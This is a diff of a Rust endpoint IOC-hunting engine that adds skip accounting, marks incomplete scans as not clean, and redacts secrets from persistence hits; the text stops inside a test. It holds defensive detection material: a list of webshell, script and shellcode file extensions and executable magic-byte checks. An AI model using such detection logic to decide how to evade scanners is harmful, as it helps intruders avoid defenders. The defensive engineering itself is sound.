@@ -1,16 +1,18 @@
 use crate::envelope::VerifiedIntent;
+pub use crate::hunt_walk::{
+    classify_hash_candidate, is_interesting_file_magic, HashCandidateMode,
+};
+use crate::hunt_walk::{collect_dir_entries_bounded, hash_file_with_mode, RootWalkMeta};
 use crate::receipt::{
-    max_chunked_payload_bytes, redact_cmdline, sanitize_field, ArReceiptBody, HuntHitReceipt,
-    HuntRootCoverageReceipt, MAX_RECEIPT_PART_BYTES,
+    max_chunked_payload_bytes, redact_cmdline, redact_secret_text, sanitize_field, ArReceiptBody,
+    HuntHitReceipt, HuntRootCoverageReceipt, MAX_RECEIPT_PART_BYTES,
 };
 use crate::target::HuntQuery;
 use crate::{finish_outcome, stream_sha256_bounded, verified_body, EndpointHost, ExecutionOutcome};
 use std::collections::{BTreeSet, HashMap, HashSet};
-use std::fs::{self, File};
-use std::io::{Read, Seek, SeekFrom};
-use std::path::{Path, PathBuf};
-use std::time::{Duration, Instant, UNIX_EPOCH};
-use vindex_ar_win32::{is_reparse_metadata, HuntRootSpec};
+use std::path::Path;
+use std::time::{Duration, Instant};
+use vindex_ar_win32::HuntRootSpec;
 
 pub const HUNT_DEFAULT_DEADLINE_SECS: u64 = 15;
 pub const HUNT_PROCESS_HASH_BUDGET_SECS: u64 = 3;
@@ -26,23 +28,7 @@ pub const MAX_HUNT_CONFIG_HASH_BYTES: u64 = 2 * 1024 * 1024;
 pub const MAX_HUNT_RAW_BLOB_BYTES: u64 = 4 * 1024 * 1024;
 pub const MAX_HUNT_PROCESSES: usize = 1_024;
 pub const MAX_HUNT_PERSISTENCE: usize = 2_048;
-
-/// Executable, library, script, webshell, shortcut, and container extensions hashed directly
-/// without requiring a PE (`MZ`) or ELF (`\x7fELF`) magic header (`VAC-H1-1`).
-const DIRECT_HASH_EXTS: &[&str] = &[
-    // Executables & native libraries
-    "exe", "dll", "sys", "scr", "ocx", "cpl", "drv", "msi", "msp", "com", "pif", "so", "ko",
-    "dylib", "elf", "out", // Scripts & loaders
-    "ps1", "psm1", "psd1", "bat", "cmd", "vbs", "vbe", "js", "jse", "wsf", "wsh", "hta", "sh",
-    "bash", "zsh", "py", "pl", "rb", "lua", "awk", // Webshells & app-server payloads
-    "aspx", "asp", "ashx", "asmx", "ascx", "cshtml", "vbhtml", "php", "phtml", "php5", "jsp",
-    "jspx", "cfm", "cgi", "war", "jar", "class",
-    // Shortcuts, disk containers, archives & installers
-    "lnk", "iso", "img", "vhd", "vhdx", "chm", "sct", "inf", "reg", "zip", "7z", "rar", "tar",
-    "gz", "tgz",
-];
-
-const RAW_BLOB_EXTS: &[&str] = &["bin", "dat", "raw", "dmp", "sc", "shellcode"];
+pub(crate) const MAX_SKIPPED_SCOPES: usize = 32;
 
 #[derive(Debug, Clone)]
 pub struct HuntLimits {
@@ -81,156 +67,10 @@ impl Default for HuntLimits {
     }
 }
 
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-pub enum HashCandidateMode {
-    Direct,
-    MagicProbe,
-    Skip,
-}
-
-pub fn classify_hash_candidate(
-    path: &Path,
-    size: u64,
-    name_hit: bool,
-    limits: &HuntLimits,
-) -> HashCandidateMode {
-    if size > limits.max_hash_bytes {
-        return HashCandidateMode::Skip;
-    }
-    if name_hit {
-        return HashCandidateMode::Direct;
-    }
-    let ext = path
-        .extension()
-        .and_then(|e| e.to_str())
-        .map(|s| s.to_ascii_lowercase());
-    if let Some(ext_s) = ext.as_deref() {
-        if DIRECT_HASH_EXTS.contains(&ext_s) {
-            return HashCandidateMode::Direct;
-        }
-        if ext_s == "config" && size <= MAX_HUNT_CONFIG_HASH_BYTES {
-            return HashCandidateMode::Direct;
-        }
-        if RAW_BLOB_EXTS.contains(&ext_s) && size <= limits.max_raw_blob_bytes {
-            return HashCandidateMode::Direct;
-        }
-    }
-    if size >= 2 {
-        HashCandidateMode::MagicProbe
-    } else {
-        HashCandidateMode::Skip
-    }
-}
-
-/// True when the leading bytes match an executable, script shebang, Windows LNK,
-/// or bytecode magic header (catches renamed PEs/ELFs regardless of filename/extension
-/// without triggering on OOXML `.docx`/`.xlsx` ZIP headers; `.zip`/`.jar`/`.war` are
-/// handled directly by extension in `DIRECT_HASH_EXTS`).
-pub fn is_interesting_file_magic(buf: &[u8]) -> bool {
-    if buf.len() >= 2 && (&buf[..2] == b"MZ" || &buf[..2] == b"#!") {
-        return true;
-    }
-    if buf.len() >= 4 {
-        let head = &buf[..4];
-        if head == b"\x7fELF"
-            || head == [0x4C, 0x00, 0x00, 0x00]
-            || head == [0xCA, 0xFE, 0xBA, 0xBE]
-        {
-            return true;
-        }
-    }
-    false
-}
-
 fn contains_ci(haystack: &str, needle: &str) -> bool {
     haystack
         .to_ascii_lowercase()
         .contains(&needle.to_ascii_lowercase())
-}
-
-fn hash_file_with_mode(
-    file: &mut File,
-    mode: HashCandidateMode,
-    max_bytes: u64,
-    deadline: Instant,
-) -> Result<Option<String>, &'static str> {
-    match mode {
-        HashCandidateMode::Skip => Ok(None),
-        HashCandidateMode::Direct => stream_sha256_bounded(file, max_bytes, deadline).map(Some),
-        HashCandidateMode::MagicProbe => {
-            let mut magic = [0u8; 4];
-            let n = file.read(&mut magic).map_err(|_| "hash_failed")?;
-            if !is_interesting_file_magic(&magic[..n]) {
-                return Ok(None);
-            }
-            file.seek(SeekFrom::Start(0)).map_err(|_| "hash_failed")?;
-            stream_sha256_bounded(file, max_bytes, deadline).map(Some)
-        }
-    }
-}
-
-struct RootWalkMeta {
-    entries: Vec<(PathBuf, u64, i64)>,
-    metadata_truncated: bool,
-    depth_truncated: bool,
-    deadline_hit: bool,
-}
-
-#[allow(clippy::too_many_arguments)]
-fn collect_dir_entries_bounded(
-    dir: &Path,
-    depth: usize,
-    limits: &HuntLimits,
-    deadline: Instant,
-    out: &mut RootWalkMeta,
-) {
-    if Instant::now() >= deadline {
-        out.deadline_hit = true;
-        return;
-    }
-    if depth > limits.max_depth {
-        out.depth_truncated = true;
-        return;
-    }
-    if out.entries.len() >= limits.max_metadata_per_root {
-        out.metadata_truncated = true;
-        return;
-    }
-    let Ok(rd) = fs::read_dir(dir) else {
-        return;
-    };
-    for entry in rd.flatten() {
-        if Instant::now() >= deadline {
-            out.deadline_hit = true;
-            return;
-        }
-        if out.entries.len() >= limits.max_metadata_per_root {
-            out.metadata_truncated = true;
-            return;
-        }
-        let path = entry.path();
-        let Ok(meta) = fs::symlink_metadata(&path) else {
-            continue;
-        };
-        if is_reparse_metadata(&meta) {
-            continue;
-        }
-        if meta.is_dir() {
-            if depth >= limits.max_depth {
-                out.depth_truncated = true;
-            } else {
-                collect_dir_entries_bounded(&path, depth + 1, limits, deadline, out);
-            }
-        } else if meta.is_file() {
-            let mtime = meta
-                .modified()
-                .ok()
-                .and_then(|t| t.duration_since(UNIX_EPOCH).ok())
-                .map(|d| d.as_secs() as i64)
-                .unwrap_or(0);
-            out.entries.push((path, meta.len(), mtime));
-        }
-    }
 }
 
 struct HuntAccum {
@@ -239,6 +79,8 @@ struct HuntAccum {
     checked_scopes: Vec<String>,
     root_coverage: Vec<HuntRootCoverageReceipt>,
     reasons: BTreeSet<&'static str>,
+    skipped_scopes: Vec<String>,
+    skipped_count: usize,
     scan_truncated: bool,
     deadline_reached: bool,
     scanned_processes: usize,
@@ -257,6 +99,8 @@ impl HuntAccum {
             checked_scopes: Vec::new(),
             root_coverage: Vec::new(),
             reasons: BTreeSet::new(),
+            skipped_scopes: Vec::new(),
+            skipped_count: 0,
             scan_truncated: false,
             deadline_reached: false,
             scanned_processes: 0,
@@ -286,6 +130,21 @@ impl HuntAccum {
         self.reasons.insert(reason);
     }
 
+    fn record_skip(&mut self, reason: &'static str, scope: &str) {
+        self.mark_truncated(reason);
+        self.skipped_count = self.skipped_count.saturating_add(1);
+        if self.skipped_scopes.len() < MAX_SKIPPED_SCOPES {
+            let formatted = if scope.contains(':') && scope.starts_with(reason) {
+                sanitize_field(scope, 200)
+            } else {
+                sanitize_field(&format!("{reason}:{scope}"), 200)
+            };
+            if !self.skipped_scopes.contains(&formatted) {
+                self.skipped_scopes.push(formatted);
+            }
+        }
+    }
+
     fn mark_deadline(&mut self) {
         self.deadline_reached = true;
         self.scan_truncated = true;
@@ -308,7 +167,12 @@ fn is_standard_os_process_image(path: &str) -> bool {
 
 fn is_under_extra_roots(path: &str, extra_roots: &[String]) -> bool {
     let low = path.to_ascii_lowercase();
-    extra_roots.iter().any(|r| low.starts_with(&r.to_ascii_lowercase()))
+    extra_roots.iter().any(|r| {
+        let rlow = r.trim_end_matches(['\\', '/']).to_ascii_lowercase();
+        low == rlow
+            || (low.starts_with(&rlow)
+                && matches!(low.as_bytes().get(rlow.len()), Some(b'\\' | b'/')))
+    })
 }
 
 fn scan_processes_phase(
@@ -408,9 +272,24 @@ fn scan_processes_phase(
                                     }
                                     None
                                 }
-                                Err(_) => None,
+                                Err("file_too_large") => {
+                                    acc.record_skip("hash_size_cap", &p.image_path);
+                                    None
+                                }
+                                Err(_) => {
+                                    acc.record_skip("file_unreadable", &p.image_path);
+                                    None
+                                }
                             },
-                            Err(_) => None,
+                            Err(e) => {
+                                let code = if e == "reparse_target_mismatch" {
+                                    "reparse_skipped"
+                                } else {
+                                    "file_unreadable"
+                                };
+                                acc.record_skip(code, &p.image_path);
+                                None
+                            }
                         };
                         hash_cache.insert(cache_key, computed.clone());
                         computed
@@ -452,6 +331,39 @@ fn scan_processes_phase(
     }
 }
 
+/// Extract only matching line(s) from multi-line file-based persistence and redact secrets (F4).
+fn format_persistence_hit_detail(subtype: &str, raw_detail: &str, terms: &[&str]) -> String {
+    if subtype == "ssh_authorized_keys" {
+        return redact_secret_text(raw_detail, 256);
+    }
+    let is_file_backed = matches!(
+        subtype,
+        "shell_profile" | "cron" | "systemd_unit" | "systemd_user_unit" | "ld_preload"
+    );
+    if is_file_backed {
+        let mut matched_lines: Vec<String> = Vec::new();
+        for line in raw_detail.lines() {
+            let trimmed = line.trim();
+            if trimmed.is_empty() {
+                continue;
+            }
+            if terms.iter().any(|t| contains_ci(trimmed, t)) {
+                matched_lines.push(redact_secret_text(trimmed, 160));
+                if matched_lines.len() >= 3 {
+                    break;
+                }
+            }
+        }
+        if !matched_lines.is_empty() {
+            return sanitize_field(&matched_lines.join(" ; "), 256);
+        }
+        // Location matched (e.g. filename like `.bashrc`), not a line inside the file:
+        // never emit raw file text that could carry unrelated env secrets (F4).
+        return format!("matched_path_only (lines={})", raw_detail.lines().count());
+    }
+    redact_secret_text(raw_detail, 256)
+}
+
 fn scan_persistence_phase(
     query: &HuntQuery,
     host: &dyn EndpointHost,
@@ -473,16 +385,35 @@ fn scan_persistence_phase(
         acc.mark_deadline();
         return;
     }
-    let (entries, scanned, persist_trunc, persist_deadline) =
-        host.collect_hunt_persistence(deadline, limits.max_persistence);
-    acc.scanned_persistence = scanned;
-    if persist_deadline {
+    let res = host.collect_hunt_persistence(deadline, limits.max_persistence);
+    acc.scanned_persistence = res.scanned;
+    if res.deadline_hit {
         acc.mark_deadline();
-    } else if persist_trunc {
-        acc.mark_truncated("persistence_cap");
+    } else if res.truncated {
+        if res.truncation_reasons.is_empty() {
+            acc.mark_truncated("persistence_cap");
+        } else {
+            for r in &res.truncation_reasons {
+                acc.mark_truncated(r);
+            }
+        }
+    }
+    for scope in &res.skipped_scopes {
+        let reason = scope
+            .split_once(':')
+            .map(|(r, _)| match r {
+                "reparse_skipped" => "reparse_skipped",
+                "user_dir_cap" => "user_dir_cap",
+                "persist_dir_cap" => "persist_dir_cap",
+                "persist_unreadable" => "persist_unreadable",
+                "depth_cap" => "depth_cap",
+                _ => "persistence_cap",
+            })
+            .unwrap_or("persistence_cap");
+        acc.record_skip(reason, scope);
     }
 
-    for entry in entries {
+    for entry in res.entries {
         if Instant::now() >= deadline {
             acc.mark_deadline();
             break;
@@ -491,17 +422,95 @@ fn scan_persistence_phase(
             .iter()
             .any(|t| contains_ci(&entry.location, t) || contains_ci(&entry.detail, t));
         if matched {
+            let safe_detail = format_persistence_hit_detail(entry.subtype, &entry.detail, &p_terms);
             acc.push_hit_unique(
                 HuntHitReceipt {
                     kind: "persistence".to_string(),
                     subtype: entry.subtype.to_string(),
                     location: sanitize_field(&entry.location, 256),
-                    detail: redact_cmdline(&entry.detail),
+                    detail: safe_detail,
                     sha256: None,
                 },
                 limits.max_hits,
             );
         }
+    }
+}
+
+fn push_incomplete_root(
+    acc: &mut HuntAccum,
+    root: String,
+    priority: u8,
+    files_skipped: usize,
+    deadline_reached: bool,
+) {
+    acc.root_coverage.push(HuntRootCoverageReceipt {
+        root,
+        priority,
+        files_discovered: 0,
+        files_scanned: 0,
+        files_hashed: 0,
+        files_skipped,
+        hits: 0,
+        truncated: true,
+        deadline_reached,
+        completed: false,
+    });
+}
+
+enum FileHashStep {
+    Hashed { sha: String, matched: bool },
+    NotCandidate,
+    Skipped { reason: &'static str },
+    Timeout { hit_global_deadline: bool },
+}
+
+fn evaluate_file_hash_step(
+    fp: &Path,
+    size: u64,
+    name_hit: bool,
+    want_sha: &str,
+    host: &dyn EndpointHost,
+    limits: &HuntLimits,
+    deadlines: (Instant, Instant),
+) -> FileHashStep {
+    let (root_deadline, global_deadline) = deadlines;
+    let mode = classify_hash_candidate(fp, size, name_hit, limits);
+    match mode {
+        HashCandidateMode::SkipNonCandidate => return FileHashStep::NotCandidate,
+        HashCandidateMode::SkipOversize => {
+            return FileHashStep::Skipped {
+                reason: "hash_size_cap",
+            };
+        }
+        HashCandidateMode::Direct | HashCandidateMode::MagicProbe => {}
+    }
+    let mut f = match host.open_hunt_file(fp) {
+        Ok(fh) => fh,
+        Err(e) => {
+            let reason = if e == "reparse_target_mismatch" {
+                "reparse_skipped"
+            } else {
+                "file_unreadable"
+            };
+            return FileHashStep::Skipped { reason };
+        }
+    };
+    match hash_file_with_mode(&mut f, mode, limits.max_hash_bytes, root_deadline) {
+        Ok(Some(h)) => {
+            let matched = h.eq_ignore_ascii_case(want_sha);
+            FileHashStep::Hashed { sha: h, matched }
+        }
+        Ok(None) => FileHashStep::NotCandidate,
+        Err("hash_timeout") => FileHashStep::Timeout {
+            hit_global_deadline: Instant::now() >= global_deadline,
+        },
+        Err("file_too_large") => FileHashStep::Skipped {
+            reason: "hash_size_cap",
+        },
+        Err(_) => FileHashStep::Skipped {
+            reason: "file_unreadable",
+        },
     }
 }
 
@@ -516,55 +525,21 @@ fn scan_single_root(
     let root_label = sanitize_field(&spec.path.to_string_lossy(), 200);
     if Instant::now() >= deadline {
         acc.mark_deadline();
-        acc.root_coverage.push(HuntRootCoverageReceipt {
-            root: root_label,
-            priority: spec.priority,
-            files_discovered: 0,
-            files_scanned: 0,
-            files_hashed: 0,
-            hits: 0,
-            truncated: true,
-            deadline_reached: true,
-            completed: false,
-        });
+        push_incomplete_root(acc, root_label, spec.priority, 1, true);
         return;
     }
     if acc.scanned_files >= limits.max_total_files {
-        acc.mark_truncated("total_file_cap");
-        acc.root_coverage.push(HuntRootCoverageReceipt {
-            root: root_label,
-            priority: spec.priority,
-            files_discovered: 0,
-            files_scanned: 0,
-            files_hashed: 0,
-            hits: 0,
-            truncated: true,
-            deadline_reached: false,
-            completed: false,
-        });
+        acc.record_skip("total_file_cap", &root_label);
+        push_incomplete_root(acc, root_label, spec.priority, 1, false);
         return;
     }
     if acc.hits.len() >= limits.max_hits {
-        acc.mark_truncated("hit_cap");
-        acc.root_coverage.push(HuntRootCoverageReceipt {
-            root: root_label,
-            priority: spec.priority,
-            files_discovered: 0,
-            files_scanned: 0,
-            files_hashed: 0,
-            hits: 0,
-            truncated: true,
-            deadline_reached: false,
-            completed: false,
-        });
+        acc.record_skip("hit_cap", &root_label);
+        push_incomplete_root(acc, root_label, spec.priority, 1, false);
         return;
     }
 
     acc.checked_scopes.push(format!("files:{root_label}"));
-    // Fair per-root wall-clock cap for auto-discovered roots (priority >= 1) prevents one
-    // slow directory (e.g. a user Downloads folder with large installers) from starving
-    // remaining staging and top-level roots; caller-supplied extra_roots (priority 0) get
-    // the full remaining hunt deadline.
     let root_deadline = if spec.priority == 0 {
         deadline
     } else {
@@ -575,11 +550,13 @@ fn scan_single_root(
         metadata_truncated: false,
         depth_truncated: false,
         deadline_hit: false,
+        unreadable_dirs: 0,
+        unreadable_entries: 0,
+        reparse_skipped: 0,
+        skipped_scopes: Vec::new(),
     };
     collect_dir_entries_bounded(&spec.path, 0, limits, root_deadline, &mut walk);
 
-    // Prioritize newest-modified files first so dense directories (>600 old files)
-    // still surface recent drops immediately (`VAC-H1-1`).
     walk.entries.sort_by(|a, b| {
         b.2.cmp(&a.2).then_with(|| {
             a.0.to_string_lossy()
@@ -592,28 +569,58 @@ fn scan_single_root(
     let remaining_total = limits.max_total_files.saturating_sub(acc.scanned_files);
     let root_budget = limits.max_files_per_root.min(remaining_total);
 
-    let mut root_truncated = walk.metadata_truncated || walk.depth_truncated || walk.deadline_hit;
+    let mut root_truncated = walk.metadata_truncated
+        || walk.depth_truncated
+        || walk.deadline_hit
+        || walk.unreadable_dirs > 0
+        || walk.unreadable_entries > 0
+        || walk.reparse_skipped > 0;
     let mut root_deadline_hit = walk.deadline_hit && Instant::now() >= deadline;
+    let mut root_skipped = walk.unreadable_dirs + walk.unreadable_entries + walk.reparse_skipped;
+
     if walk.metadata_truncated {
-        acc.mark_truncated("root_metadata_cap");
+        acc.record_skip("root_metadata_cap", &root_label);
     }
     if walk.depth_truncated {
         acc.mark_truncated("depth_cap");
+    }
+    if walk.unreadable_dirs > 0 {
+        acc.mark_truncated("root_unreadable");
+    }
+    if walk.unreadable_entries > 0 {
+        acc.mark_truncated("entry_unreadable");
+    }
+    if walk.reparse_skipped > 0 {
+        acc.mark_truncated("reparse_skipped");
+    }
+    for scope in &walk.skipped_scopes {
+        let reason = scope
+            .split_once(':')
+            .map(|(r, _)| match r {
+                "root_unreadable" => "root_unreadable",
+                "entry_unreadable" => "entry_unreadable",
+                "reparse_skipped" => "reparse_skipped",
+                "depth_cap" => "depth_cap",
+                _ => "root_unreadable",
+            })
+            .unwrap_or("root_unreadable");
+        acc.record_skip(reason, scope);
     }
     if walk.deadline_hit {
         if Instant::now() >= deadline {
             acc.mark_deadline();
         } else {
-            acc.mark_truncated("root_time_cap");
+            acc.record_skip("root_time_cap", &root_label);
         }
     }
     if files_discovered > root_budget {
         root_truncated = true;
-        if remaining_total < limits.max_files_per_root {
-            acc.mark_truncated("total_file_cap");
+        let cap_reason = if remaining_total < limits.max_files_per_root {
+            "total_file_cap"
         } else {
-            acc.mark_truncated("root_file_cap");
-        }
+            "root_file_cap"
+        };
+        acc.record_skip(cap_reason, &root_label);
     }
 
     let mut root_scanned = 0usize;
@@ -630,12 +637,12 @@ fn scan_single_root(
         }
         if now >= root_deadline {
             root_truncated = true;
-            acc.mark_truncated("root_time_cap");
+            acc.record_skip("root_time_cap", &root_label);
             break;
         }
         if acc.hits.len() >= limits.max_hits {
             root_truncated = true;
-            acc.mark_truncated("hit_cap");
+            acc.record_skip("hit_cap", &root_label);
             break;
         }
         root_scanned += 1;
@@ -647,31 +654,38 @@ fn scan_single_root(
         let mut sha_hit = false;
 
         if let Some(want_sha) = query.sha256.as_deref() {
-            let mode = classify_hash_candidate(&fp, size, name_hit, limits);
-            if mode != HashCandidateMode::Skip {
-                if let Ok(mut f) = host.open_hunt_file(&fp) {
-                    match hash_file_with_mode(&mut f, mode, limits.max_hash_bytes, root_deadline) {
-                        Ok(Some(h)) => {
-                            root_hashed += 1;
-                            acc.hashed_files += 1;
-                            if h.eq_ignore_ascii_case(want_sha) {
-                                sha_hit = true;
-                            }
-                            sha_out = Some(h);
-                        }
-                        Ok(None) => {}
-                        Err("hash_timeout") => {
-                            root_truncated = true;
-                            if Instant::now() >= deadline {
-                                root_deadline_hit = true;
-                                acc.mark_deadline();
-                            } else {
-                                acc.mark_truncated("root_time_cap");
-                            }
-                            break;
-                        }
-                        Err(_) => {}
+            match evaluate_file_hash_step(
+                &fp,
+                size,
+                name_hit,
+                want_sha,
+                host,
+                limits,
+                (root_deadline, deadline),
+            ) {
+                FileHashStep::Hashed { sha, matched } => {
+                    root_hashed += 1;
+                    acc.hashed_files += 1;
+                    sha_hit = matched;
+                    sha_out = Some(sha);
+                }
+                FileHashStep::NotCandidate => {}
+                FileHashStep::Skipped { reason } => {
+                    root_skipped += 1;
+                    root_truncated = true;
+                    acc.record_skip(reason, &fp_str);
+                }
+                FileHashStep::Timeout {
+                    hit_global_deadline,
+                } => {
+                    root_truncated = true;
+                    if hit_global_deadline {
+                        root_deadline_hit = true;
+                        acc.mark_deadline();
+                    } else {
+                        acc.record_skip("root_time_cap", &root_label);
                     }
+                    break;
                 }
             }
         }
@@ -699,7 +713,9 @@ fn scan_single_root(
         }
     }
 
-    let completed = !root_truncated && !root_deadline_hit;
+    let uncapped_dropped = files_discovered.saturating_sub(root_scanned);
+    let total_root_skipped = root_skipped.saturating_add(uncapped_dropped);
+    let completed = !root_truncated && !root_deadline_hit && total_root_skipped == 0;
     if completed {
         acc.roots_completed += 1;
     }
@@ -709,8 +725,9 @@ fn scan_single_root(
         files_discovered,
         files_scanned: root_scanned,
         files_hashed: root_hashed,
+        files_skipped: total_root_skipped,
         hits: root_hits,
-        truncated: root_truncated,
+        truncated: root_truncated || total_root_skipped > 0,
         deadline_reached: root_deadline_hit,
         completed,
     });
@@ -785,17 +802,49 @@ pub fn run_hunt_ioc(
     // 3. Generic bounded filesystem walk when sha256 or name IOC is requested.
     if query.sha256.is_some() || query.name.is_some() {
         let discovery = host.discover_hunt_roots(&query.extra_roots, limits.max_roots);
-        acc.roots_discovered = discovery.total_discovered;
+        acc.roots_discovered = discovery
+            .total_discovered
+            .saturating_add(discovery.unavailable_extra_roots.len());
         if discovery.truncated {
-            acc.mark_truncated("root_count_cap");
+            if discovery.truncation_reasons.is_empty() {
+                acc.mark_truncated("root_count_cap");
+            } else {
+                for r in &discovery.truncation_reasons {
+                    acc.mark_truncated(r);
+                }
+            }
+        }
+        for scope in &discovery.skipped_scopes {
+            let reason = scope
+                .split_once(':')
+                .map(|(r, _)| match r {
+                    "user_dir_cap" => "user_dir_cap",
+                    "root_unreadable" => "root_unreadable",
+                    "root_count_cap" => "root_count_cap",
+                    "reparse_skipped" => "reparse_skipped",
+                    _ => "root_count_cap",
+                })
+                .unwrap_or("root_count_cap");
+            acc.record_skip(reason, scope);
+        }
+        // F2: never silently drop unavailable caller-supplied extra_roots.
+        for (raw_root, reason) in &discovery.unavailable_extra_roots {
+            let label = sanitize_field(raw_root, 200);
+            acc.record_skip(reason, &label);
+            push_incomplete_root(&mut acc, label, 0, 1, false);
         }
         for spec in &discovery.roots {
             scan_single_root(spec, query, host, &limits, deadline, &mut acc);
         }
     }
 
-    // F4 invariant: a truncated or deadline-interrupted walk can NEVER report clean=true.
-    let truncated_any = acc.scan_truncated || acc.deadline_reached;
+    // F1/F2/F4 invariant: any truncation, deadline, skipped scope, or incomplete root
+    // makes the receipt partial with clean=false.
+    let truncated_any = acc.scan_truncated
+        || acc.deadline_reached
+        || acc.skipped_count > 0
+        || !acc.skipped_scopes.is_empty()
+        || acc.roots_completed < acc.roots_discovered;
     let hit_count = acc.hits.len();
     let clean = hit_count == 0 && !truncated_any;
     let status = if truncated_any { "partial" } else { "ok" };
@@ -808,6 +857,8 @@ pub fn run_hunt_ioc(
     body.scan_truncated = Some(truncated_any);
     body.deadline_reached = Some(acc.deadline_reached);
     body.truncation_reasons = Some(acc.reasons.into_iter().map(str::to_string).collect());
+    body.skipped_scopes = Some(acc.skipped_scopes);
+    body.skipped_count = Some(acc.skipped_count);
     body.roots_discovered = Some(acc.roots_discovered);
     body.roots_completed = Some(acc.roots_completed);
     body.root_coverage = Some(acc.root_coverage);
@@ -820,4 +871,176 @@ pub fn run_hunt_ioc(
 
     trim_hunt_to_chunk_budget(&mut body, hmac_key.is_some());
     finish_outcome(0, true, None, body, hmac_key)
+}
+
+#[cfg(test)]
+mod r_hunt1_engine_tests {
+    use super::*;
+    use crate::envelope::CompiledAction;
+    use std::fs::{self, File};
+    use vindex_ar_win32::{
+        AuthenticodeInfo, HuntDiscoveryResult, HuntPersistenceEntry, HuntPersistenceResult,
+        HuntProcessEntry, ProcessModulesSnapshot, ProcessSocket, ProcessTreeSnapshot, TcpOwner,
+    };
+
+    struct TestHost {
+        disc: HuntDiscoveryResult,
+        pers: HuntPersistenceResult,
+        limits: HuntLimits,
+        locked_name: Option<String>,
+    }
+
+    impl EndpointHost for TestHost {
+        fn open_verified_file(&self, _: &str) -> Result<(File, String), &'static str> { Err("unused") }
+        fn read_zone_identifier(&self, _: &File) -> Option<String> { None }
+        fn verify_authenticode(&self, _: &str, _: Option<&File>) -> AuthenticodeInfo { AuthenticodeInfo::default() }
+        fn lookup_tcp_owner(&self, _: std::net::IpAddr) -> Result<Option<TcpOwner>, &'static str> { Err("unused") }
+        fn enumerate_process_modules(&self, _: u32, _: u64) -> Result<ProcessModulesSnapshot, &'static str> { Err("unused") }
+        fn snapshot_process_tree(&self, _: u32, _: u8, _: usize) -> Result<ProcessTreeSnapshot, &'static str> { Err("unused") }
+        fn list_sockets_for_pids(&self, _: &[u32], _: usize) -> Result<(Vec<ProcessSocket>, bool), &'static str> { Err("unused") }
+        fn hunt_limits(&self) -> HuntLimits { self.limits.clone() }
+        fn discover_hunt_roots(&self, _: &[String], _: usize) -> HuntDiscoveryResult { self.disc.clone() }
+        fn enumerate_hunt_processes(&self, _: usize) -> Result<(Vec<HuntProcessEntry>, bool), &'static str> { Ok((vec![], false)) }
+        fn collect_hunt_persistence(&self, _: Instant, _: usize) -> HuntPersistenceResult { self.pers.clone() }
+        fn open_hunt_file(&self, path: &Path) -> Result<File, &'static str> {
+            if let Some(lock) = &self.locked_name {
+                if path.to_string_lossy().contains(lock) {
+                    return Err("open_failed");
+                }
+            }
+            vindex_ar_win32::open_hunt_file(path)
+        }
+    }
+
+    fn run_q(host: &TestHost, q: HuntQuery) -> serde_json::Value {
+        let intent = VerifiedIntent {
+            action: CompiledAction::HuntIoc(q.clone()),
+            target: "sha256=-,name=x,persist=-,parent=-".into(),
+            tenant_uuid: "00000000-0000-4000-8000-000000000001".into(),
+            wazuh_instance_id: "wazuh-primary".into(),
+            enrollment_ref: format!("sha256:{}", "a".repeat(64)),
+            agent_id: "007".into(),
+            execution_id: "11111111-2222-4333-8444-555555555555".into(),
+            nonce: "0".repeat(32),
+            issued_at: 1_765_600_000,
+            expires_at: 1_765_600_120,
+            key_id: "ed25519:0123456789abcdef".into(),
+            intent_sha256: "b".repeat(64),
+        };
+        let out = run_hunt_ioc(&intent, "a1", &q, host, None);
+        serde_json::from_str(&out.receipt_lines[0]).unwrap()
+    }
+
+    #[test]
+    fn f1_all_skip_classes_f2_extra_root_and_f4_secret_redaction() {
+        let base = std::env::temp_dir().join(format!("vindex-rhunt1-eng-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&base);
+        let q_hash = HuntQuery { sha256: Some("f".repeat(64)), name: None, persist: None, parent: None, extra_roots: vec![] };
+
+        // 1) F1 chmod 000 dir holding target -> partial, clean=false, root_unreadable named.
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let r_perm = base.join("perm_root");
+            let secret_sub = r_perm.join("locked_dir");
+            fs::create_dir_all(&secret_sub).unwrap();
+            fs::write(secret_sub.join("drop.exe"), b"MZpayload").unwrap();
+            fs::set_permissions(&secret_sub, fs::Permissions::from_mode(0o000)).unwrap();
+            let h = TestHost {
+                disc: HuntDiscoveryResult { roots: vec![HuntRootSpec { path: r_perm.clone(), priority: 1 }], total_discovered: 1, ..Default::default() },
+                pers: HuntPersistenceResult::default(), limits: HuntLimits::default(), locked_name: None,
+            };
+            let v = run_q(&h, q_hash.clone());
+            fs::set_permissions(&secret_sub, fs::Permissions::from_mode(0o755)).unwrap();
+            assert_eq!((&v["status"], &v["clean"], &v["scan_truncated"]), (&serde_json::json!("partial"), &serde_json::json!(false), &serde_json::json!(true)));
+            assert!(v["truncation_reasons"].as_array().unwrap().iter().any(|r| r == "root_unreadable"));
+            assert!(v["skipped_scopes"].as_array().unwrap().iter().any(|s| s.as_str().unwrap_or("").contains("locked_dir")));
+        }
+
+        // 2) F1 locked/unreadable file -> partial, clean=false, file_unreadable named.
+        let r_lock = base.join("lock_root");
+        fs::create_dir_all(&r_lock).unwrap();
+        fs::write(r_lock.join("locked_target.exe"), b"MZpayload").unwrap();
+        let h_lock = TestHost {
+            disc: HuntDiscoveryResult { roots: vec![HuntRootSpec { path: r_lock, priority: 1 }], total_discovered: 1, ..Default::default() },
+            pers: HuntPersistenceResult::default(), limits: HuntLimits::default(), locked_name: Some("locked_target.exe".into()),
+        };
+        let v_lock = run_q(&h_lock, q_hash.clone());
+        assert_eq!((&v_lock["status"], &v_lock["clean"]), (&serde_json::json!("partial"), &serde_json::json!(false)));
+        assert!(v_lock["truncation_reasons"].as_array().unwrap().iter().any(|r| r == "file_unreadable"));
+        assert!(v_lock["skipped_scopes"].as_array().unwrap().iter().any(|s| s.as_str().unwrap_or("").contains("locked_target.exe")));
+
+        // 3) F1 symlink/junction loop + oversize file (>max_hash_bytes) + per-root cap -> all partial, clean=false.
+        let r_loop = base.join("loop_root");
+        fs::create_dir_all(&r_loop).unwrap();
+        #[cfg(unix)]
+        std::os::unix::fs::symlink(&r_loop, r_loop.join("self_loop")).unwrap();
+        let h_loop = TestHost {
+            disc: HuntDiscoveryResult { roots: vec![HuntRootSpec { path: r_loop, priority: 1 }], total_discovered: 1, ..Default::default() },
+            pers: HuntPersistenceResult::default(), limits: HuntLimits::default(), locked_name: None,
+        };
+        let v_loop = run_q(&h_loop, q_hash.clone());
